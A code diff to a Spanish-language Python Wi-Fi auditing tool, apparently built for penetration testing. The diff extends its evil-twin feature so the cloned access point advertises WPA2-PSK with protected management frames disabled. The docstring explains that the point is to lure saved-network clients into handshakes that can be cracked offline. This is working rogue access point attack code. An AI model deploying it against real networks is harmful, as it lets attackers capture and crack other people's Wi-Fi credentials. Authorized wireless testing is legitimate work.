@@ -1599,14 +1599,22 @@ def _restaurar_si_monitor(interfaz):
         (t('wifi.restaurar_si_monitor.missing_interface', 'la interfaz {value} no existe; si hay monitor activo desactiva antes ({detail}mon) o responde otra interfaz', value=interfaz, detail=interfaz)))
 
 
-def evil_twin(interfaz, ssid, canal=1, segundos=60, seco=False):
-    """Clon abierto del SSID con hostapd+dnsmasq; cuenta qué clientes se asocian."""
+def evil_twin(interfaz, ssid, canal=1, segundos=60, seco=False, clave=None):
+    """Clon (abierto o WPA2-PSK con --clave) del SSID con hostapd+dnsmasq;
+    cuenta qué clientes se asocian. Con clave el clon anuncia el mismo
+    cifrado que el original: los clientes con la red guardada intentan el
+    4-way handshake contra nosotros y M1+M2 son crackables offline aunque
+    no conozcamos la PSK (el M3 nuestro fallará y el cliente reintentará).
+    ieee80211w=0: el clon NUNCA negocia PMF, aunque el AP real lo tenga."""
     if not ssid or len(ssid) > 32:
         raise ValueError((t('wifi.evil_twin.invalid_ssid', '--ssid debe tener 1-32 caracteres')))
+    if clave is not None and not 8 <= len(clave) <= 63:
+        raise ValueError((t('wifi.evil_twin.invalid_clave', '--clave debe tener 8-63 caracteres')))
     if not 10 <= segundos <= 600:
         raise ValueError((t('wifi.evil_twin.invalid_duration', '--segundos debe estar entre 10 y 600')))
     if seco:
-        print(('Plan: ' + t('wifi.evil_twin.plan', "AP abierto '{value}' canal {detail} por {extra}s en {context}; se perderá el WiFi durante la prueba y se contarán las asociaciones entrantes", value=ssid, detail=canal, extra=segundos, context=interfaz)))
+        plan = t('wifi.evil_twin.plan_wpa', "AP WPA2-PSK '{value}' canal {detail} por {extra}s en {context} (sin PMF; handshakes entrantes convertibles offline)", value=ssid, detail=canal, extra=segundos, context=interfaz) if clave else t('wifi.evil_twin.plan', "AP abierto '{value}' canal {detail} por {extra}s en {context}; se perderá el WiFi durante la prueba y se contarán las asociaciones entrantes", value=ssid, detail=canal, extra=segundos, context=interfaz)
+        print(('Plan: ' + plan))
         return 0
     interfaz = _restaurar_si_monitor(interfaz)
     modo = _modo_interfaz(interfaz)
@@ -1622,7 +1630,10 @@ def evil_twin(interfaz, ssid, canal=1, segundos=60, seco=False):
     conf.write_text(
         f"interface={interfaz}\ndriver=nl80211\nssid={ssid}\n"
         f"hw_mode={'g' if canal <= 14 else 'a'}\nchannel={canal}\n"
-        "ieee80211n=1\nwmm_enabled=0\n", encoding="utf-8")
+        "ieee80211n=1\nwmm_enabled=0\n"
+        + (f"auth_algs=1\nwpa=2\nwpa_passphrase={clave}\n"
+           "wpa_key_mgmt=WPA-PSK\nrsn_pairwise=CCMP\nieee80211w=0\n"
+           if clave else ""), encoding="utf-8")
     pids = []
     nmcli = shutil.which("nmcli") or shutil.which("nmcli", path="/usr/bin")
     try:
@@ -2095,6 +2106,8 @@ def main():
     twin_parser.add_argument("--ssid", required=True)
     twin_parser.add_argument("--canal", type=int, default=1)
     twin_parser.add_argument("--segundos", type=int, default=60)
+    twin_parser.add_argument("--clave", help="clon WPA2-PSK con esta clave "
+                                             "(vacío = AP abierto)")
     twin_parser.add_argument("--dry-run", action="store_true")
     mgt_parser = sub.add_parser("wifi-enterprise")
     mgt_parser.add_argument("--interfaz", required=True)
@@ -2171,7 +2184,7 @@ def main():
                         args.dry_run)
         if args.accion == "wifi-evil-twin":
             return evil_twin(args.interfaz, args.ssid, args.canal, args.segundos,
-                             args.dry_run)
+                             args.dry_run, clave=args.clave)
         if args.accion == "wifi-enterprise":
             return enterprise(args.interfaz, args.banda, args.segundos,
                               args.forzar, args.dry_run)
